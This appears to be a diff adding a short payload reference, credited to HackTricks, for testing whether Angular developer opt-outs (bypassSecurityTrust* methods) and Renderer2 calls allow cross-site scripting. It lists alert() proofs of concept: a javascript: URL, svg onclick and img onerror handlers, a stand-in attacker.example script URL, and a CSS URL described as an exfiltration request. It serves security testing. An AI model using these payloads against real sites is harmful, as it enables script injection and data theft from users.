@@ -1,0 +1,21 @@
+# Example values that become dangerous when passed to the matching bypassSecurityTrust* method with
+# untrusted input. Source: HackTricks Angular. Use to confirm a developer opt-out is exploitable.
+#
+# bypassSecurityTrustUrl  -> in an [href], executes on click:
+javascript:alert()
+#
+# bypassSecurityTrustResourceUrl -> attacker-controlled [src] for <iframe>/<script src> (code-loading)
+#   any attacker URL, e.g. https://attacker.example/payload
+#
+# bypassSecurityTrustHtml -> event handlers render live (inline <script> won't run, on* does):
+<h1>html tag</h1><svg onclick="alert('bypassSecurityTrustHtml')" style=display:block>blah</svg>
+#
+# bypassSecurityTrustStyle -> CSS injection / outbound exfil request from a [style] binding:
+background-image: url(https://example.com/exfil/a)
+#
+# bypassSecurityTrustScript -> UNPREDICTABLE: source could not execute template JS this way; needs a
+#   working PoC before claiming execution.
+#
+# --- Renderer2 XSS (no built-in prevention) ---
+# setAttribute(el,'onerror','alert(1)') on an <img src=1>
+# setProperty(el,'innerHTML','<img src=1 onerror=alert(1)>')
